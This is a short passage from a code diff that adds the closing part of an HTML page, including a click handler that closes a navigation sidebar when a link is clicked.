+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
